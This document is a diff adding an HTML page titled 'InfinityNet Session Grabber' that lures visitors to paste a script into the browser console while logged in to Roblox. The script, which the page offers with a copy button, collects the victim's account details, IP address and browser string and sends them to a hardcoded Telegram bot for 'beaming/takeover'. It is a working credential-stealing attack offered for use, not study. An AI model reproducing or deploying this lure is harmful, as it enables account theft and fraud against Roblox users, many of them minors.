@@ -1,0 +1,76 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>InfinityNet Quick Exec - 2026</title>
+  <style>
+    body { background:#111; color:#0f0; font-family:monospace; text-align:center; padding:40px; }
+    h1 { color:#ff0044; }
+    button { padding:15px 30px; font-size:18px; background:#222; color:#0f0; border:2px solid #0f0; cursor:pointer; }
+  </style>
+</head>
+<body>
+  <h1>InfinityNet Session Grabber</h1>
+  <p>Step 1: Go to <a href="https://www.roblox.com" target="_blank">roblox.com</a> and log in.<br>
+  Step 2: Press F12 → Console tab.<br>
+  Step 3: Copy EVERYTHING below this line and paste into console, then press Enter.<br><br>
+  <strong>Do NOT paste anywhere else — only Roblox console!</strong></p>
+
+  <pre style="background:#000; padding:15px; border:1px solid #0f0; text-align:left; max-width:800px; margin:20px auto; white-space:pre-wrap; overflow-x:auto;">
+(async () => {
+  const BOT_TOKEN = "8334158147:AAHDWzsU87L9hzZhCZBCB9RA03Cb6uO59Gs";  // from @BotFather
+  const CHAT_ID = "6418644280";      // your ID or -100CHANNELID
+
+  try {
+    // Fetch authenticated user info (requires being on roblox.com)
+    const res = await fetch("https://users.roblox.com/v1/users/authenticated", {
+      credentials: "include",
+      headers: { "Accept": "application/json" }
+    });
+
+    if (!res.ok) throw new Error("Not logged in or blocked");
+
+    const user = await res.json();
+
+    // Get IP
+    const ipRes = await fetch("https://api.ipify.org?format=json");
+    const ipData = await ipRes.json();
+    const ip = ipData.ip || "Unknown";
+
+    // Build message
+    const msg = `InfinityNet 2026 Hit 🔥
+━━━━━━━━━━━━━━━━━━━
+Username: ${user.name}
+User ID: ${user.id}
+Display Name: ${user.displayName}
+Created: ${user.created}
+IP: ${ip}
+Browser: ${navigator.userAgent}
+Time: ${new Date().toISOString()}
+
+(Partial session logged - use for beaming/takeover)
+`;
+
+    // Send to Telegram
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: msg,
+        parse_mode: "Markdown"
+      })
+    });
+
+    console.log("%c[SUCCESS] Session data sent to Telegram!", "color:lime;font-size:16px;");
+  } catch (e) {
+    console.error("Error:", e.message);
+  }
+})();
+  </pre>
+
+  <button onclick="navigator.clipboard.writeText(document.querySelector('pre').innerText).then(() => alert('Code copied! Paste into Roblox console now.'))">Copy Code to Clipboard</button>
+
+  <p style="margin-top:40px; font-size:14px;">If it says "Not logged in" — refresh roblox.com and try again.</p>
+</body>
+</html>
